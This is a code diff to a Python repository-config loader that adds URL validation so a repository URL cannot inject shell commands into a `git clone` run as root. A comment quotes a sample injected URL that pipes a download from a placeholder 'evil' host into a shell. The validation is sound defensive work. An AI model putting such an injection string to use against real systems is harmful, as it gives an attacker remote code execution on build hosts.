@@ -43,6 +43,31 @@ class RepositoryError(RuntimeError):
     """The repository file, or a value in it, cannot be used."""
 
 
+#: A repository URL must be a plain git remote and nothing else. The value is
+#: interpolated into a `git clone` that runs as root on every build host, so a
+#: character that the shell treats specially (`;`, `|`, `$`, backtick, spaces,
+#: quotes, redirection) must never appear -- otherwise a crafted URL such as
+#: "https://x.git; curl http://evil|sh #" would execute on the host. This is the
+#: single choke point: every clone resolves through load(), so validating here
+#: neutralises injection regardless of whether an individual clone call quotes
+#: the value. Only https://, ssh:// and the scp-like git@host:path form are
+#: accepted (TLS or SSH -- no plain http://), with a conservative character set.
+_URL_ALLOWED = re.compile(r"^(?:https://|ssh://|git@)[A-Za-z0-9._~:/@+-]+$")
+
+
+def _validate_url(path, product, value):
+    """Reject a repository URL that could carry shell metacharacters."""
+    if not _URL_ALLOWED.match(value):
+        raise RepositoryError(
+            f"{path}: the repository URL for {product!r} is not a plain git "
+            f"remote: {value!r}. It must start with https:// , ssh:// or git@ "
+            f"and contain only letters, digits and the characters . _ ~ - / : "
+            f"@ + -- so a remote can never carry shell metacharacters into the "
+            f"git clone that runs as root on every host."
+        )
+    return value
+
+
 def load(path=None):
     """Read repository.json. Returns {product: url}; {} when the file is absent.
 
@@ -83,7 +108,7 @@ def load(path=None):
                 f"{path}: the repository for {product!r} must be a URL string, "
                 f"not {value!r}."
             )
-        resolved[product] = value.strip()
+        resolved[product] = _validate_url(path, product, value.strip())
     return resolved
 
 
